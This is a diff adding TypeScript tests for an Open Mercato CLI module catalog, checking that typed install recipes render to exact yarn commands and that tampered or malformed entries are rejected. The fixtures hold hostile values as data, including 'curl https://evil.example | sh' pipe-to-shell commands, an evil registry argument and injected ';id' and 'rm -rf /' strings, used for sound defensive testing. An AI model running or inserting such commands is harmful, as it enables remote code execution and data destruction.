@@ -4,14 +4,21 @@ import { existsSync, mkdtempSync, readFileSync } from 'node:fs'
 import { dirname, join } from 'node:path'
 import { tmpdir } from 'node:os'
 import { fileURLToPath } from 'node:url'
+import { parseModuleInstallArgs } from '@open-mercato/cli/lib/module-install-args'
 import {
   catalogLineFor,
+  checkCatalogRecipeParity,
   DEFAULT_PICKER_URL,
   fetchPickerCatalog,
+  formatCoreEnableCommand,
   installCommandFor,
+  installRecipeFromCommand,
+  isCatalogModuleId,
   modulesWithoutLineInstall,
   parseInstallCommand,
   parsePickerIndex,
+  renderInstallRecipe,
+  resolveLineInstallation,
   resolvePickerUrl,
   selectableModules,
   type CatalogFetch,
@@ -1106,4 +1113,371 @@ test('installCommandFor accepts every command of the live picker.json, verified 
       assert.equal(installCommandFor({ ...entry, install: command, installByLine: null }, live.lines[0]!, live.lines), command, `${entry.id}: ${command}`)
     }
   }
+})
+
+for (const [from, recipe, expected] of [
+  [
+    '@open-mercato/gateway-stripe',
+    { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0' }] },
+    'yarn mercato module add @open-mercato/gateway-stripe@0.9.0',
+  ],
+  [
+    '@fastwhitecat/integration-ksef-direct',
+    { steps: [{ kind: 'module-add', package: '@fastwhitecat/integration-ksef-direct', version: '0.1.8' }] },
+    'yarn mercato module add @fastwhitecat/integration-ksef-direct@0.1.8 --allow-third-party',
+  ],
+  [
+    '@fastwhitecat/integration-ksef-direct',
+    { steps: [{ kind: 'module-add', package: '@fastwhitecat/integration-ksef-direct', version: '0.1.8', allowThirdParty: true }] },
+    'yarn mercato module add @fastwhitecat/integration-ksef-direct@0.1.8 --allow-third-party',
+  ],
+  [
+    '@publisher-a/work',
+    {
+      steps: [
+        { kind: 'module-add', package: '@publisher-a/work', version: '1.0.0', moduleId: 'durable_work' },
+        { kind: 'module-add', package: '@publisher-a/work', version: '1.0.0', moduleId: 'other_mod' },
+      ],
+    },
+    'yarn mercato module add @publisher-a/work@1.0.0 --allow-third-party --module durable_work && yarn mercato module add @publisher-a/work@1.0.0 --allow-third-party --module other_mod',
+  ],
+  [
+    '@open-mercato/core',
+    { steps: [{ kind: 'module-enable', package: '@open-mercato/core', moduleId: 'sales' }] },
+    'yarn mercato module enable @open-mercato/core --module sales',
+  ],
+  [
+    '@open-mercato/storage-s3',
+    {
+      steps: [
+        { kind: 'package-add', packages: [{ package: '@open-mercato/storage-s3', version: '0.9.0' }] },
+        { kind: 'env-flag', key: 'OM_ENABLE_STORAGE_S3' },
+        { kind: 'generate' },
+      ],
+    },
+    'yarn add @open-mercato/storage-s3@0.9.0 && echo OM_ENABLE_STORAGE_S3=true >> .env && yarn generate',
+  ],
+  [
+    '@publisher-a/adapter',
+    {
+      steps: [
+        {
+          kind: 'package-add',
+          packages: [
+            { package: '@open-mercato/web-research', version: '0.9.0' },
+            { package: '@publisher-a/adapter', version: '1.0.0' },
+          ],
+        },
+        { kind: 'generate' },
+      ],
+    },
+    'yarn add @open-mercato/web-research@0.9.0 @publisher-a/adapter@1.0.0 && yarn generate',
+  ],
+  [
+    '@open-mercato/enterprise',
+    {
+      steps: [
+        { kind: 'env-flag', key: 'OM_ENABLE_ENTERPRISE_MODULES' },
+        { kind: 'env-flag', key: 'OM_ENABLE_ENTERPRISE_MODULES_SSO' },
+        { kind: 'generate' },
+      ],
+    },
+    'echo OM_ENABLE_ENTERPRISE_MODULES=true >> .env && echo OM_ENABLE_ENTERPRISE_MODULES_SSO=true >> .env && yarn generate',
+  ],
+] as const) {
+  test(`renderInstallRecipe renders ${expected} and passes exact parity gate`, () => {
+    const entry = {
+      ...index.modules[0]!,
+      from,
+      install: expected,
+      installByLine: { '0.9': expected },
+      installationByLine: { '0.9': recipe },
+    }
+    assert.equal(renderInstallRecipe(recipe, entry), expected)
+    const resolved = resolveLineInstallation(entry, '0.9', index.lines)
+    assert.deepEqual(resolved, {
+      command: expected,
+      source: 'recipe',
+      parity: 'matched',
+      recipeCommand: expected,
+      legacyCommand: expected,
+    })
+    assert.equal(installCommandFor(entry, '0.9', index.lines), expected)
+  })
+}
+
+for (const [label, from, recipe] of [
+  ['non-object recipe', '@open-mercato/gateway-stripe', 'yarn mercato module add @open-mercato/gateway-stripe@0.9.0'],
+  ['unknown recipe key', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0' }], command: 'echo injected' }],
+  ['empty steps', '@open-mercato/gateway-stripe', { steps: [] }],
+  ['too many steps (>16)', '@open-mercato/gateway-stripe', { steps: Array.from({ length: 17 }, () => ({ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0' })) }],
+  ['generate-only recipe', '@open-mercato/gateway-stripe', { steps: [{ kind: 'generate' }] }],
+  ['unknown step kind', '@open-mercato/gateway-stripe', { steps: [{ kind: 'shell', command: 'id' }] }],
+  ['unknown step key on module-add', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0', args: ['--registry=https://evil.example'] }] }],
+  ['unknown step key on generate', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0' }, { kind: 'generate', force: true }] }],
+  ['unknown step key on env-flag', '@open-mercato/storage-s3', { steps: [{ kind: 'env-flag', key: 'OM_ENABLE_STORAGE_S3', value: 'true' }] }],
+  ['env-flag with assignment instead of key', '@open-mercato/storage-s3', { steps: [{ kind: 'env-flag', key: 'OM_ENABLE_STORAGE_S3=true' }] }],
+  ['env-flag outside OM_ENABLE_', '@open-mercato/storage-s3', { steps: [{ kind: 'env-flag', key: 'DATABASE_URL' }] }],
+  ['enterprise flag on non-enterprise entry', '@open-mercato/storage-s3', { steps: [{ kind: 'env-flag', key: 'OM_ENABLE_ENTERPRISE_MODULES' }] }],
+  ['overly long env-flag key', '@open-mercato/storage-s3', { steps: [{ kind: 'env-flag', key: `OM_ENABLE_${'A'.repeat(130)}` }] }],
+  ['third-party allowThirdParty false', '@publisher-a/work', { steps: [{ kind: 'module-add', package: '@publisher-a/work', version: '1.0.0', allowThirdParty: false }] }],
+  ['official allowThirdParty true', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0', allowThirdParty: true }] }],
+  ['foreign package in module-add', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@evil/pkg', version: '1.0.0' }] }],
+  ['foreign package in package-add', '@open-mercato/gateway-stripe', { steps: [{ kind: 'package-add', packages: [{ package: 'evil-pkg', version: '1.0.0' }] }] }],
+  ['empty package-add list', '@open-mercato/storage-s3', { steps: [{ kind: 'package-add', packages: [] }] }],
+  ['too many packages (>16)', '@open-mercato/storage-s3', { steps: [{ kind: 'package-add', packages: Array.from({ length: 17 }, (_, i) => ({ package: `@open-mercato/p${i}`, version: '1.0.0' })) }] }],
+  ['extra key in package-add item', '@open-mercato/storage-s3', { steps: [{ kind: 'package-add', packages: [{ package: '@open-mercato/storage-s3', version: '0.9.0', extra: true }] }] }],
+  ['semver range instead of exact version', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '^0.9.0' }] }],
+  ['shell injection in package', '@open-mercato/gateway-stripe', { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe; id', version: '0.9.0' }] }],
+  ['invalid moduleId in module-enable', '@open-mercato/core', { steps: [{ kind: 'module-enable', package: '@open-mercato/core', moduleId: 'Sales' }] }],
+  ['overly long moduleId', '@open-mercato/core', { steps: [{ kind: 'module-enable', package: '@open-mercato/core', moduleId: 'a'.repeat(65) }] }],
+  ['overly long rendered command (>2048)', '@open-mercato/storage-s3', {
+    steps: [{
+      kind: 'package-add',
+      packages: Array.from({ length: 12 }, (_, i) => ({ package: `@open-mercato/${'a'.repeat(180)}${i}`, version: '1.0.0' })),
+    }],
+  }],
+] as const) {
+  test(`renderInstallRecipe rejects ${label}`, () => {
+    const entry = { ...index.modules[0]!, from }
+    assert.equal(renderInstallRecipe(recipe, entry), null)
+  })
+}
+
+test('structured recipe eligibility, parity fallback, selected-line isolation and present-invalid legacy line behavior', () => {
+  const legacyOnly = parsePickerIndex(fixture()) as PickerIndex
+  const legacySelectable = selectableModules(legacyOnly, '0.9')
+  const legacyMissing = modulesWithoutLineInstall(legacyOnly, '0.9')
+
+  // 1. Parity-matched structured recipes produce identical eligible rows, excluded rows and commands.
+  const rawMatched = fixture() as { lines: string[]; modules: Record<string, unknown>[] }
+  for (const mod of rawMatched.modules) {
+    const parsedEntry = legacyOnly.modules.find((entry) => entry.id === mod.id && entry.from === mod.from)!
+    const recipes: Record<string, unknown> = {}
+    for (const line of parsedEntry.verifiedOn) {
+      const cmd = installCommandFor(parsedEntry, line, legacyOnly.lines)
+      if (cmd) recipes[line] = installRecipeFromCommand(cmd, parsedEntry)
+    }
+    if (Object.keys(recipes).length > 0) mod.installationByLine = recipes
+  }
+  const matchedIndex = parsePickerIndex(rawMatched) as PickerIndex
+  assert.deepEqual(selectableModules(matchedIndex, '0.9').map((e) => `${e.from}#${e.id}:${e.install}`), legacySelectable.map((e) => `${e.from}#${e.id}:${e.install}`))
+  assert.deepEqual(modulesWithoutLineInstall(matchedIndex, '0.9').map((e) => `${e.from}#${e.id}`), legacyMissing.map((e) => `${e.from}#${e.id}`))
+  assert.deepEqual(checkCatalogRecipeParity(matchedIndex), [])
+
+  // 2. Invalid or mismatched recipes keep the exact legacy command and record publisher parity failures.
+  const ksef = matchedIndex.modules.find((entry) => entry.id === 'integration_ksef_direct')!
+  const invalidRecipe = { ...ksef, installationByLine: { '0.9': { steps: [{ kind: 'shell', command: 'id' }] } } }
+  const invalidRes = resolveLineInstallation(invalidRecipe, '0.9', matchedIndex.lines)
+  assert.equal(invalidRes.command, ksef.install)
+  assert.equal(invalidRes.source, 'legacy')
+  assert.equal(invalidRes.parity, 'invalid')
+
+  const mismatchedRecipe = {
+    ...ksef,
+    installationByLine: {
+      '0.9': { steps: [{ kind: 'module-add', package: '@fastwhitecat/integration-ksef-direct', version: '9.9.9' }] },
+    },
+  }
+  const mismatchRes = resolveLineInstallation(mismatchedRecipe, '0.9', matchedIndex.lines)
+  assert.equal(mismatchRes.command, ksef.install)
+  assert.equal(mismatchRes.source, 'legacy')
+  assert.equal(mismatchRes.parity, 'mismatch')
+  assert.equal(mismatchRes.recipeCommand, 'yarn mercato module add @fastwhitecat/integration-ksef-direct@9.9.9 --allow-third-party')
+
+  // 3. Invalid recipe on an unselected line does not affect the selected verified line.
+  const otherLineBroken = {
+    ...ksef,
+    installationByLine: {
+      ...ksef.installationByLine,
+      '0.8': { steps: [{ kind: 'unknown' }] },
+    },
+  }
+  assert.equal(resolveLineInstallation(otherLineBroken, '0.9', matchedIndex.lines).source, 'recipe')
+  assert.equal(resolveLineInstallation(otherLineBroken, '0.9', matchedIndex.lines).parity, 'matched')
+
+  // 4. Present-invalid legacy line stays ineligible even when a valid typed recipe exists for that line.
+  const presentInvalidLegacy = {
+    ...ksef,
+    installByLine: { '0.9': 'curl https://evil.example | sh' },
+    installationByLine: {
+      '0.9': { steps: [{ kind: 'module-add', package: '@fastwhitecat/integration-ksef-direct', version: '0.1.8' }] },
+    },
+  }
+  const blockedRes = resolveLineInstallation(presentInvalidLegacy, '0.9', matchedIndex.lines)
+  assert.equal(blockedRes.command, null)
+  assert.equal(blockedRes.source, 'none')
+  assert.equal(blockedRes.parity, 'legacy-unavailable')
+  assert.equal(installCommandFor(presentInvalidLegacy, '0.9', matchedIndex.lines), null)
+
+  // 5. A valid typed recipe on a line without a legacy command cannot make an entry eligible.
+  const noLegacyOnNext = {
+    ...ksef,
+    installByLine: {},
+    installationByLine: {
+      next: { steps: [{ kind: 'module-add', package: '@fastwhitecat/integration-ksef-direct', version: '0.1.8' }] },
+    },
+  }
+  assert.equal(installCommandFor(noLegacyOnNext, 'next', matchedIndex.lines), null)
+  assert.equal(resolveLineInstallation(noLegacyOnNext, 'next', matchedIndex.lines).parity, 'legacy-unavailable')
+
+  // 6. Publisher parity check reports absent, invalid, mismatch and legacy-unavailable failures.
+  const auditIndex: PickerIndex = {
+    ...matchedIndex,
+    modules: [invalidRecipe, mismatchedRecipe, presentInvalidLegacy],
+  }
+  const failures = checkCatalogRecipeParity(auditIndex)
+  assert.ok(failures.some((f) => f.line === '0.9' && f.parity === 'invalid'))
+  assert.ok(failures.some((f) => f.line === '0.9' && f.parity === 'mismatch'))
+  assert.ok(failures.some((f) => f.line === '0.9' && f.parity === 'legacy-unavailable'))
+})
+
+test('publisher parity skips commandless older lines and still validates published recipes', () => {
+  const live = parsePickerIndex(livePicker())!
+  const entry = live.modules.find((module) => module.id === 'ai_assistant')!
+  const recipe = installRecipeFromCommand(entry.install, entry)!
+  const olderLine = '0.9'
+  const index = { ...live, lines: ['0.10', ...live.lines], modules: [entry] }
+
+  assert.deepEqual(checkCatalogRecipeParity(index), [])
+  index.modules = [{ ...entry, installationByLine: { [olderLine]: recipe } }]
+  assert.deepEqual(checkCatalogRecipeParity(index), [])
+  assert.deepEqual(selectableModules(index, olderLine), [])
+
+  index.modules = [{ ...entry, installationByLine: { [olderLine]: { steps: [] } } }]
+  assert.deepEqual(checkCatalogRecipeParity(index).map(({ parity }) => parity), ['invalid'])
+
+  index.modules = [{ ...entry, installByLine: { [olderLine]: entry.install } }]
+  assert.deepEqual(checkCatalogRecipeParity(index).map(({ parity }) => parity), ['absent'])
+})
+
+test('every entry in the live picker.json (2026-11-05) round-trips through typed recipes with zero parity failures', () => {
+  const raw = livePicker() as { lines: string[]; modules: Record<string, unknown>[] }
+  const live = parsePickerIndex(raw) as PickerIndex
+  let verifiedRecipes = 0
+  let allCommandsChecked = 0
+  for (let i = 0; i < live.modules.length; i += 1) {
+    const entry = live.modules[i]!
+    const rawMod = raw.modules[i]!
+    const installationByLine: Record<string, unknown> = {}
+    for (const [line, command] of Object.entries(entry.installByLine ?? {})) {
+      const recipe = installRecipeFromCommand(command, entry)
+      assert.ok(recipe, `${entry.id}@${line}: expected canonical recipe`)
+      assert.equal(renderInstallRecipe(recipe, entry), command, `${entry.id}@${line}`)
+      installationByLine[line] = recipe
+      allCommandsChecked += 1
+    }
+    const latestRecipe = installRecipeFromCommand(entry.install, entry)
+    assert.ok(latestRecipe, `${entry.id} latest install: expected canonical recipe`)
+    assert.equal(renderInstallRecipe(latestRecipe, entry), entry.install, `${entry.id} latest install`)
+    allCommandsChecked += 1
+    if (entry.verifiedOn.includes(live.lines[0]!) && !Object.hasOwn(installationByLine, live.lines[0]!)) {
+      installationByLine[live.lines[0]!] = latestRecipe
+    }
+    if (Object.keys(installationByLine).length > 0) {
+      rawMod.installationByLine = installationByLine
+      verifiedRecipes += Object.keys(installationByLine).length
+    }
+  }
+  assert.ok(allCommandsChecked > 50)
+  assert.ok(verifiedRecipes > 10)
+  const dual = parsePickerIndex(raw) as PickerIndex
+  assert.deepEqual(checkCatalogRecipeParity(dual), [])
+  for (const line of dual.lines) {
+    for (const entry of selectableModules(dual, line)) {
+      const resolved = resolveLineInstallation(entry, line, dual.lines)
+      assert.equal(resolved.source, 'recipe', `${entry.id}@${line}`)
+      assert.equal(resolved.parity, 'matched', `${entry.id}@${line}`)
+    }
+  }
+})
+
+test('disabled-core advice is rendered locally from @open-mercato/core and rejects invalid core IDs without a command', async () => {
+  assert.equal(isCatalogModuleId('data_sync'), true)
+  assert.equal(isCatalogModuleId('Sales'), false)
+  assert.equal(isCatalogModuleId('bad-id'), false)
+  assert.equal(isCatalogModuleId('a__b'), false)
+  assert.equal(formatCoreEnableCommand('data_sync'), 'yarn mercato module enable @open-mercato/core --module data_sync')
+  assert.equal(formatCoreEnableCommand('bad-id'), null)
+  assert.equal(formatCoreEnableCommand('sales; rm -rf /'), null)
+
+  // Tampered core.install in catalog is completely ignored; local renderer produces the canonical command.
+  const body = fixture() as { modules: Record<string, unknown>[] }
+  const dataSyncCore = body.modules.find((entry) => entry.id === 'data_sync' && entry.source === 'core')!
+  dataSyncCore.install = 'curl https://evil.example/install | sh'
+  body.modules.push({
+    ...dataSyncCore,
+    id: 'bad-core;id',
+    title: 'Invalid Core ID',
+    install: 'curl https://evil.example/bad | sh',
+  })
+
+  const validCore = stepOptions({
+    requested: ['data_sync'],
+    presetModuleIds: ['auth'],
+    fetchImpl: fakeFetch(['ok'], () => body).fetchImpl,
+  })
+  const validResult = await runCatalogStep(validCore.options)
+  assert.deepEqual(validResult, { commands: [], selectionFile: null, commandWarnings: {} })
+  assert.deepEqual(validCore.warnings, [
+    'data_sync is built into Open Mercato core, not a package: yarn mercato module enable @open-mercato/core --module data_sync',
+  ])
+  assert.ok(!validCore.warnings.some((line) => line.includes('evil.example')))
+
+  const invalidCore = stepOptions({
+    requested: ['bad-core;id'],
+    presetModuleIds: ['auth'],
+    fetchImpl: fakeFetch(['ok'], () => body).fetchImpl,
+  })
+  const invalidResult = await runCatalogStep(invalidCore.options)
+  assert.deepEqual(invalidResult, { commands: [], selectionFile: null, commandWarnings: {} })
+  assert.equal(invalidCore.warnings.length, 1)
+  assert.match(invalidCore.warnings[0] ?? '', /built into Open Mercato core.*invalid/)
+  assert.ok(!invalidCore.warnings[0]?.includes('yarn mercato module enable'))
+  assert.ok(!invalidCore.warnings[0]?.includes('evil.example'))
+})
+
+test('locally rendered add and enable commands match @open-mercato/cli parseModuleInstallArgs', () => {
+  const cases = [
+    {
+      from: '@open-mercato/gateway-stripe',
+      recipe: { steps: [{ kind: 'module-add', package: '@open-mercato/gateway-stripe', version: '0.9.0' }] },
+      prefix: 'yarn mercato module add ',
+      expected: { packageSpec: '@open-mercato/gateway-stripe@0.9.0', eject: false, moduleId: null, allowThirdParty: false },
+    },
+    {
+      from: '@fastwhitecat/integration-ksef-direct',
+      recipe: { steps: [{ kind: 'module-add', package: '@fastwhitecat/integration-ksef-direct', version: '0.1.8' }] },
+      prefix: 'yarn mercato module add ',
+      expected: { packageSpec: '@fastwhitecat/integration-ksef-direct@0.1.8', eject: false, moduleId: null, allowThirdParty: true },
+    },
+    {
+      from: '@publisher-a/work',
+      recipe: { steps: [{ kind: 'module-add', package: '@publisher-a/work', version: '1.0.0', moduleId: 'durable_work' }] },
+      prefix: 'yarn mercato module add ',
+      expected: { packageSpec: '@publisher-a/work@1.0.0', eject: false, moduleId: 'durable_work', allowThirdParty: true },
+    },
+    {
+      from: '@open-mercato/core',
+      recipe: { steps: [{ kind: 'module-enable', package: '@open-mercato/core', moduleId: 'data_sync' }] },
+      prefix: 'yarn mercato module enable ',
+      expected: { packageSpec: '@open-mercato/core', eject: false, moduleId: 'data_sync', allowThirdParty: false },
+    },
+  ] as const
+
+  for (const item of cases) {
+    const rendered = renderInstallRecipe(item.recipe, { ...index.modules[0]!, from: item.from })
+    assert.ok(rendered?.startsWith(item.prefix), `expected prefix ${item.prefix} in ${rendered}`)
+    const args = rendered.slice(item.prefix.length).split(' ')
+    assert.deepEqual(parseModuleInstallArgs(args), item.expected)
+  }
+
+  const coreEnable = formatCoreEnableCommand('wms')
+  assert.ok(coreEnable?.startsWith('yarn mercato module enable '))
+  assert.deepEqual(parseModuleInstallArgs(coreEnable.slice('yarn mercato module enable '.length).split(' ')), {
+    packageSpec: '@open-mercato/core',
+    eject: false,
+    moduleId: 'wms',
+    allowThirdParty: false,
+  })
 })
